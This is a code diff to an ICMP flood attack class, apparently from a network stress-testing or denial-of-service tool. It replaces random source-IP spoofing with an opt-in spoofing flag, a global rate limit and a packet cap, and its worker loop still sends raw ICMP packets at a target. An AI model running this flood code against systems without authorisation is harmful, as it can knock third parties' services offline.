@@ -1,10 +1,10 @@
 import asyncio
-import random
 from typing import Any
 
 import structlog
 
 from attack.base import BaseAttacker
+from core.rate_controller import GlobalRateController
 from utils.packet import PacketCrafter
 
 logger = structlog.get_logger(__name__)
@@ -20,6 +20,9 @@ class ICMPFloodAttack(BaseAttacker):
         rate: int = 1000,
         packet_size: int = 64,
         threads: int = 10,
+        spoof: bool = False,
+        source_ip: str = "",
+        max_packets: int = 0,
         **kwargs: Any,
     ) -> None:
         if not PacketCrafter.PACKET_AVAILABLE:
@@ -27,22 +30,31 @@ class ICMPFloodAttack(BaseAttacker):
             self.session.fail("scapy not available")
             return
 
-        per_thread_rate = max(1, rate // threads)
-        interval = 1.0 / per_thread_rate if per_thread_rate > 0 else 0.001
+        if spoof and not source_ip:
+            self.session.fail("ICMP spoofing requires an explicit owned source_ip")
+            return
+        controller = GlobalRateController(rate)
 
         async def worker() -> None:
             while not self.session.is_stopped:
                 await self.session._pause_event.wait()
-                src_ip = f"{random.randint(1, 223)}.{random.randint(0, 255)}.{random.randint(0, 255)}.{random.randint(1, 255)}"
-                pkt = PacketCrafter.craft_icmp(src_ip, target, payload_size=packet_size)
+                await controller.acquire()
+                if max_packets and self.session.stats.requests_attempted >= max_packets:
+                    self.session.stop()
+                    return
+                self.session.stats.requests_attempted += 1
+                pkt = PacketCrafter.craft_icmp(source_ip or None, target, payload_size=packet_size)
                 if pkt and PacketCrafter.send_raw(pkt):
                     self.session.stats.packets_sent += 1
+                    self.session.stats.packets_local_sent += 1
                     self.session.stats.bytes_sent += packet_size + 28
                 else:
                     self.session.stats.errors += 1
-                await asyncio.sleep(interval)
+                if max_packets and self.session.stats.requests_attempted >= max_packets:
+                    self.session.stop()
 
         tasks = [asyncio.create_task(worker()) for _ in range(threads)]
+        self.session._rate_samples = controller.samples
 
         try:
             await self.session.wait_for_stop()
